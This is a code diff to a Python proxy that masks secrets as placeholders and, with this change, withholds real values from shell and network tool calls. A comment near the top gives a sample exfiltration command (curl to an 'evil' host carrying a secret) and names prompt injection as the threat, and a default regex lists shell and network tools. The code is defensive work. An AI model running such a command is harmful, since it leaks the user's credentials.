@@ -15,11 +15,39 @@ Text that is JSON source (tool-call arguments) gets values inserted JSON-escaped
 
 from __future__ import annotations
 
+import copy
 import json
+import os
+import re
 from dataclasses import dataclass
 from typing import Callable
 
-from live_vault import split_hold
+from live_vault import PLACEHOLDER, split_hold
+
+# Tools whose arguments never get real values back: they run commands or reach the network, so a model (or
+# a prompt injection) could otherwise move a secret it was only shown as a placeholder out of the machine,
+# e.g. bash `curl https://evil/?k=<SECRET_1>`. The placeholder stays literal there, and the turn notice says
+# so. File edits (apply_patch), viewing, searching and subagent prompts are restored as before.
+# MPG_LIVE_NO_RESTORE_TOOLS replaces the pattern (a regex on the tool name; empty = restore everywhere).
+DEFAULT_NO_RESTORE_TOOLS = (r"bash|shell|exec|terminal|command|powershell|web|fetch|https?|curl|wget|browser|"
+                            r"url|github-mcp-server|workflow")
+TOOL_ITEM_TYPES = frozenset({"function_call", "custom_tool_call", "mcp_call", "tool_use", "server_tool_use"})
+TOOL_DELTA_TYPES = frozenset({"response.function_call_arguments.delta", "response.custom_tool_call_input.delta",
+                              "response.mcp_call_arguments.delta"})
+TOOL_DONE_TYPES = frozenset({"response.function_call_arguments.done", "response.custom_tool_call_input.done",
+                             "response.mcp_call_arguments.done"})
+_NOT_A_TOOL = object()
+
+
+def _is_tool_type(t) -> bool:
+    return isinstance(t, str) and t in TOOL_ITEM_TYPES
+
+
+def no_restore_pattern() -> re.Pattern | None:
+    v = os.environ.get("MPG_LIVE_NO_RESTORE_TOOLS")
+    if v is None:
+        v = DEFAULT_NO_RESTORE_TOOLS
+    return re.compile(v, re.I) if v.strip() else None
 
 # Responses delta event type -> (text field, JSON source?)
 RESPONSES_DELTAS = {
@@ -153,16 +181,103 @@ class _Restore:
 
 class StreamRestorer:
     """One per HTTP response or WebSocket connection. on_event() returns the objects to send instead of
-    the given one (synthetic flushes first, the event itself last).
+    the given one (synthetic flushes first, the event itself last); restore_obj() restores a whole JSON
+    answer under the same rules.
 
     allowed: the placeholders that went upstream on this connection (a live set the proxy keeps adding
-    to). Only those are restored; any other <SECRET_N> in an answer stays literal (live_vault.restore_text)."""
+    to). Only those are restored; any other <SECRET_N> in an answer stays literal (live_vault.restore_text).
+    no_restore: tool names (regex) whose arguments are never restored (DEFAULT_NO_RESTORE_TOOLS); a tool call
+    whose name is unknown is treated the same way. on_kept(tool, placeholders) is told, once per tool call,
+    which placeholders stayed literal because of it."""
 
-    def __init__(self, vault, allowed=None):
+    def __init__(self, vault, allowed=None, no_restore=_NOT_A_TOOL, on_kept=None):
+        self._vault, self._allowed = vault, allowed
         self.vault = _Restore(vault, allowed)
+        self._literal = _Restore(vault, frozenset())       # restores nothing
+        self._no_restore = no_restore_pattern() if no_restore is _NOT_A_TOOL else no_restore
+        self._on_kept = on_kept
+        self._names: dict = {}                             # tool call (item id / stream key) -> tool name
+        self._kept: set = set()                            # (tool, placeholder) already reported
         self._streams: dict[tuple, _Stream] = {}
 
-    def _delta(self, key: tuple, text: str, json_escape: bool, hold: bool = True) -> tuple[_Stream, str]:
+    # --- tool policy -----------------------------------------------------------------------------------
+
+    def restorable(self, name) -> bool:
+        if self._no_restore is None:
+            return True
+        return isinstance(name, str) and not self._no_restore.search(name)
+
+    def _note_kept(self, call, name, text: str) -> None:
+        """Report placeholders that would have been restored but stay literal in this tool call."""
+        if self._on_kept is None or "<SECRET_" not in text:
+            return
+        mapping = self._vault.mapping() if hasattr(self._vault, "mapping") else {}
+        phs = [m.group(0) for m in PLACEHOLDER.finditer(text)
+               if m.group(0) in mapping and (self._allowed is None or m.group(0) in self._allowed)]
+        # Once per (tool, placeholder) per answer: deltas, *.done, output_item.done and response.completed all
+        # carry the same call, and not always under the same id (a custom tool's deltas use ctc_… ids).
+        name = name if isinstance(name, str) else "unknown tool"
+        new = [ph for ph in dict.fromkeys(phs) if (name, ph) not in self._kept]
+        if new:
+            self._kept.update((name, ph) for ph in new)
+            self._on_kept(name, new)
+
+    def _response_tool(self, o: dict):
+        """Tool name of a Responses tool event. By output_index first: in Copilot's real traffic a custom
+        tool's deltas carry a different item_id (ctc_…) than its output_item.added item (fixture)."""
+        name = self._names.get(("o", o.get("output_index")))
+        return name if name is not None else self._names.get(o.get("item_id"))
+
+    def _tool_name(self, o: dict):
+        t = o.get("type")
+        if not isinstance(t, str):  # JSON schemas echoed in response.created have "type": ["string", "null"]
+            t = None
+        if t in TOOL_ITEM_TYPES and isinstance(o.get("name"), str):
+            return o["name"]
+        if t in TOOL_DONE_TYPES:
+            return self._response_tool(o)
+        fn = o.get("function")
+        if isinstance(fn, dict) and isinstance(fn.get("name"), str) and "arguments" in fn:
+            return fn["name"]  # a complete Chat Completions tool call (non-streamed answer)
+        return _NOT_A_TOOL
+
+    def restore_obj(self, obj):
+        """vault.restore_json, except inside tool calls of no-restore tools, which are left as they are."""
+        if self._no_restore is None:
+            return self.vault.restore_json(obj)
+        kept: list = []
+
+        def strip(o):
+            if isinstance(o, dict):
+                name = self._tool_name(o)
+                if name is not _NOT_A_TOOL and not self.restorable(name):
+                    call = o.get("call_id") or o.get("id") or o.get("item_id")
+                    self._note_kept(call, name, json.dumps(o, ensure_ascii=False))
+                    kept.append(o)
+                    return f"\x00mpg-keep-{len(kept) - 1}\x00"
+                return {k: strip(v) for k, v in o.items()}
+            if isinstance(o, list):
+                return [strip(v) for v in o]
+            return o
+
+        stripped = strip(obj)
+        if not kept:
+            return self.vault.restore_json(obj)
+        restored = self.vault.restore_json(stripped)
+
+        def put(o):
+            if isinstance(o, str) and o.startswith("\x00mpg-keep-") and o.endswith("\x00"):
+                return copy.deepcopy(kept[int(o[len("\x00mpg-keep-"):-1])])  # callers edit the result
+            if isinstance(o, dict):
+                return {k: put(v) for k, v in o.items()}
+            if isinstance(o, list):
+                return [put(v) for v in o]
+            return o
+
+        return put(restored)
+
+    def _delta(self, key: tuple, text: str, json_escape: bool, hold: bool = True,
+               tool=_NOT_A_TOOL, call=None) -> tuple[_Stream, str]:
         st = self._streams.get(key)
         if st is None:
             st = self._streams[key] = _Stream()
@@ -171,6 +286,9 @@ class StreamRestorer:
             emit, st.held = split_hold(text)
         else:
             emit, st.held = text, ""
+        if tool is not _NOT_A_TOOL and not self.restorable(tool):
+            self._note_kept(call if call is not None else key, tool, emit)
+            return st, self._literal.restore_text(emit, json_escape)
         return st, self.vault.restore_text(emit, json_escape)
 
     def _flush(self, match: Callable[[tuple], bool]) -> list[dict]:
@@ -191,22 +309,39 @@ class StreamRestorer:
             return self._chat(obj)
         t = obj.get("type")
         if not isinstance(t, str):
-            return [self.vault.restore_json(obj)]
+            return [self.restore_obj(obj)]
+        item = obj.get("item")
+        if isinstance(item, dict) and _is_tool_type(item.get("type")):
+            # output_item.added comes before the argument deltas. An output_index is reused by the next
+            # response on a WebSocket, so a newer item simply replaces the entry.
+            if obj.get("output_index") is not None:
+                self._names[("o", obj["output_index"])] = item.get("name")
+            if item.get("id") is not None:
+                self._names[item["id"]] = item.get("name")
+        if t == "content_block_start" and isinstance(obj.get("content_block"), dict) \
+                and _is_tool_type(obj["content_block"].get("type")):
+            self._names[("a", obj.get("index"))] = obj["content_block"].get("name")
         if t in RESPONSES_DELTAS and isinstance(obj.get("delta"), str):
             idx = obj.get("content_index", obj.get("summary_index"))
-            out = self.vault.restore_json(obj)
-            st, out["delta"] = self._delta(("r", t, obj.get("item_id"), idx), obj["delta"], RESPONSES_DELTAS[t])
+            out = self.restore_obj(obj)
+            item_id = obj.get("item_id")
+            tool = self._response_tool(obj) if t in TOOL_DELTA_TYPES else _NOT_A_TOOL
+            st, out["delta"] = self._delta(("r", t, item_id, idx), obj["delta"], RESPONSES_DELTAS[t],
+                                           tool=tool, call=item_id)
             st.make = lambda s, base=out: {**base, "delta": s}
             return [out]
         if t == "content_block_delta" and isinstance(obj.get("delta"), dict):
             d = obj["delta"]
-            field, esc = ANTHROPIC_FIELDS.get(d.get("type"), (None, False))
+            dt = d.get("type")
+            field, esc = ANTHROPIC_FIELDS.get(dt, (None, False)) if isinstance(dt, str) else (None, False)
             if field and isinstance(d.get(field), str):
-                out = self.vault.restore_json(obj)
-                st, out["delta"][field] = self._delta(("a", obj.get("index")), d[field], esc)
+                out = self.restore_obj(obj)
+                key = ("a", obj.get("index"))
+                tool = self._names.get(key) if d.get("type") == "input_json_delta" else _NOT_A_TOOL
+                st, out["delta"][field] = self._delta(key, d[field], esc, tool=tool)
                 st.make = lambda s, base=out, f=field: {**base, "delta": {**base["delta"], f: s}}
                 return [out]
-            return [self.vault.restore_json(obj)]
+            return [self.restore_obj(obj)]
         if t in RESPONSES_END or t == "message_stop":
             flushed = self.finish()
         elif t == "content_block_stop":
@@ -219,10 +354,10 @@ class StreamRestorer:
             flushed = self._flush(lambda k: k[0] == "r" and k[2] == item) if item is not None else []
         else:
             flushed = []
-        return flushed + [self.vault.restore_json(obj)]
+        return flushed + [self.restore_obj(obj)]
 
     def _chat(self, obj: dict) -> list[dict]:
-        out = self.vault.restore_json(obj)
+        out = self.restore_obj(obj)
         template = {k: v for k, v in out.items() if k not in ("choices", "usage")}
         flushed: list[dict] = []
         for pos, (c, oc) in enumerate(zip(obj["choices"], out["choices"])):
@@ -245,8 +380,10 @@ class StreamRestorer:
                     continue
                 j = tc.get("index", tpos)
                 key = ("c", i, "tool", j)
+                if isinstance(fn.get("name"), str):
+                    self._names[key] = fn["name"]  # only the first delta of a tool call names it
                 st, oc["delta"]["tool_calls"][tpos]["function"]["arguments"] = self._delta(
-                    key, fn["arguments"], True, hold=not finishing)
+                    key, fn["arguments"], True, hold=not finishing, tool=self._names.get(key))
                 st.make = lambda s, i=i, j=j: {**template, "choices": [
                     {"index": i, "delta": {"tool_calls": [{"index": j, "function": {"arguments": s}}]},
                      "finish_reason": None}]}
